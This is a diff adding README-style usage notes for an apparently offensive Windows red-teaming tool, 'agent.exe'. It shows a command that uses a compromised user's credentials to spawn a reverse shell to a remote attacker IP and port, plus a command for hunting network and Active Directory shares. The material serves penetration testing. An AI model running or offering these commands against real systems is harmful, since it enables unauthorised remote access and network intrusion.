@@ -1,0 +1,22 @@
+the newer version comes with different techniques and enhancement, and it is totally remastered from scratch to assist your pen-testing / red teaming operations. 
+
+### run-as-user windows API weaponization 
+this feature allows starting a reverse shell directly from the compromised machine using users'account credentials with ability to keep the current session active. 
+```
+agent.exe -r username password cmd.exe 
+[+] trying to Spawn a shell ....!
+[*] set RHOST >
+remoteattackerip 
+[*] set RPORT > 
+remote port 
+```
+
+### local network enumeration and share hunting 
+
+actually this feature give am accurate results in some tested environment, about sometimes firewalls will stop it from working, but it is very helpful to 
+retrieve information about local connected devices and available shares in AD or local network
+
+```
+agent.exe -nds 
+```
+ 
